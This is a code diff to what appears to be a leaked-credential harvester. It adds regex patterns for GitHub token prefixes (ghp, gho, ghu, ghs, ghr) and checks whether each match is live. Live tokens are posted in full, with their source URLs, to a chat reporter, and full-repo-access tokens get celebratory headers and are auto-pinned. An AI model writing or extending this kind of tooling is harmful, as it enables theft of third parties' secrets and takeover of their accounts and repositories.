@@ -115,6 +115,10 @@ KEY_PATTERNS: Dict[str, re.Pattern] = {
     "slack_user":       re.compile(r'xoxp-[0-9]{10,13}-[0-9]{10,13}-[A-Za-z0-9]{24}'),
     "github_pat":       re.compile(r'ghp_[A-Za-z0-9]{36}'),
     "github_oauth":     re.compile(r'gho_[A-Za-z0-9]{36}'),
+    "github_token":     re.compile(r'(?:ghp|gho|ghu|ghs|ghr)_[A-Za-z0-9]{36,}'),
+    "github_user":      re.compile(r'ghu_[A-Za-z0-9]{36,}'),
+    "github_server":    re.compile(r'ghs_[A-Za-z0-9]{36,}'),
+    "github_refresh":   re.compile(r'ghr_[A-Za-z0-9]{36,}'),
     "google_api":       re.compile(r'AIza[A-Za-z0-9_-]{35}'),
     "telegram_bot":     re.compile(r'[0-9]{8,10}:[A-Za-z0-9_-]{35}'),
     "discord_bot":      re.compile(r'[MN][A-Za-z0-9]{23,}\.[A-Za-z0-9_-]{6}\.[A-Za-z0-9_-]{27,}'),
@@ -221,6 +225,10 @@ class KeyValidator:
             "slack_user":    self._validate_slack,
             "github_pat":    self._validate_github,
             "github_oauth":  self._validate_github,
+            "github_token":  self._validate_github,
+            "github_user":   self._validate_github,
+            "github_server": self._validate_github,
+            "github_refresh": self._validate_github,
             "google_api":    self._validate_google_api,
             "telegram_bot":  self._validate_telegram,
             "discord_bot":   self._validate_discord,
@@ -440,6 +448,13 @@ class KeyValidator:
                 )
                 perms = ", ".join(result.permissions[:10]) if result.permissions else "unknown"
 
+                _is_github = result.key_type in (
+                    "github_token", "github_pat", "github_oauth",
+                    "github_user", "github_server", "github_refresh",
+                )
+                _github_full_access = _is_github and (
+                    "repo" in result.permissions or "write:packages" in result.permissions
+                )
                 if is_live_sk:
                     # Fire emoji header for live SK keys
                     text = (
@@ -448,6 +463,22 @@ class KeyValidator:
                         f"Risk: <b>{result.risk_level}</b>\n"
                         f"Key: <code>{result.key_value}</code>\n"
                         f"Full: <code>{result.key_full}</code>\n"
+                        f"Confidence: {result.confidence:.0%}\n"
+                        f"Source: <code>{source_url}</code>\n"
+                    )
+                elif _github_full_access:
+                    text = (
+                        f"🔥🐙 <b>LIVE GITHUB TOKEN — FULL REPO ACCESS!</b> 🔥\n"
+                        f"Type: <b>{result.key_type}</b>\n"
+                        f"Token: <code>{result.key_full}</code>\n"
+                        f"Confidence: {result.confidence:.0%}\n"
+                        f"Source: <code>{source_url}</code>\n"
+                    )
+                elif _is_github:
+                    text = (
+                        f"🐙 <b>LIVE GITHUB TOKEN!</b>\n"
+                        f"Type: <b>{result.key_type}</b>\n"
+                        f"Token: <code>{result.key_full}</code>\n"
                         f"Confidence: {result.confidence:.0%}\n"
                         f"Source: <code>{source_url}</code>\n"
                     )
@@ -467,8 +498,8 @@ class KeyValidator:
 
                 try:
                     msg = await self.reporter.send_message(text)
-                    # Auto-pin live SK findings
-                    if is_live_sk and msg:
+                    # Auto-pin live SK and full-access GitHub findings
+                    if (is_live_sk or _github_full_access) and msg:
                         try:
                             await self.reporter.pin_message(msg)
                         except Exception as e:
